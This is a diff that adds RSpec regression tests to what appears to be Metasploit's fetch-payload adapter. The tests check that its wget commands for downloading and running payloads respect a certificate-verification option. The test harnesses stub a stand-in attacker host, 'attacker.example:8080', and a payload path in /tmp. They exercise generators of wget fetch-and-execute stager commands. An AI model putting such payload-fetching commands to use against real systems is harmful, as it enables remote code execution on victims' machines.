@@ -375,4 +375,93 @@ RSpec.describe Msf::Payload::Adapter::Fetch do
       expect(cmd).not_to include('-sk')
     end
   end
+
+  # Regression coverage for wget honoring FETCH_CHECK_CERT over HTTPS. The HTTPS
+  # branch used to hardcode `--no-check-certificate` (disabling verification),
+  # so setting FETCH_CHECK_CERT had no effect for wget even though curl, GET,
+  # and TNFTP already respected it.
+  describe '#_generate_wget_command HTTPS certificate verification' do
+    let(:harness_class) do
+      Class.new do
+        include Msf::Payload::Adapter::Fetch
+
+        def initialize
+          @datastore = { 'FETCH_CHECK_CERT' => false }
+        end
+        attr_accessor :datastore
+
+        def fetch_protocol
+          'HTTPS'
+        end
+
+        def download_uri(_uri)
+          'attacker.example:8080/payload_uri'
+        end
+
+        def _remote_destination
+          '/tmp/payload'
+        end
+
+        def _execute_add(get_file_cmd)
+          get_file_cmd
+        end
+      end
+    end
+
+    subject(:harness) { harness_class.new }
+
+    it 'skips certificate verification with --no-check-certificate when FETCH_CHECK_CERT is false' do
+      cmd = harness.send(:_generate_wget_command, 'payload_uri', false)
+      expect(cmd).to include('--no-check-certificate')
+    end
+
+    it 'verifies the certificate (no --no-check-certificate) when FETCH_CHECK_CERT is true' do
+      harness.datastore['FETCH_CHECK_CERT'] = true
+      cmd = harness.send(:_generate_wget_command, 'payload_uri', false)
+      expect(cmd).to include('wget -qO ')
+      expect(cmd).not_to include('--no-check-certificate')
+    end
+  end
+
+  # Regression coverage for the FETCH_PIPE wget path
+  # (Msf::Payload::Adapter::Fetch::Pipe#_generate_wget_pipe), which likewise
+  # hardcoded `--no-check-certificate` and ignored FETCH_CHECK_CERT.
+  describe '#_generate_wget_pipe HTTPS certificate verification' do
+    let(:harness_class) do
+      Class.new do
+        include Msf::Payload::Adapter::Fetch::Pipe
+
+        def initialize
+          @datastore = { 'FETCH_CHECK_CERT' => false }
+        end
+        attr_accessor :datastore
+
+        def fetch_protocol
+          'HTTPS'
+        end
+
+        def windows?
+          false
+        end
+
+        def srvnetloc
+          'attacker.example:8080'
+        end
+      end
+    end
+
+    subject(:harness) { harness_class.new }
+
+    it 'keeps --no-check-certificate when FETCH_CHECK_CERT is false' do
+      cmd = harness.send(:_generate_wget_pipe, 'pipe_uri')
+      expect(cmd).to include('--no-check-certificate')
+    end
+
+    it 'drops --no-check-certificate when FETCH_CHECK_CERT is true' do
+      harness.datastore['FETCH_CHECK_CERT'] = true
+      cmd = harness.send(:_generate_wget_pipe, 'pipe_uri')
+      expect(cmd).to include('wget -qO- https://')
+      expect(cmd).not_to include('--no-check-certificate')
+    end
+  end
 end
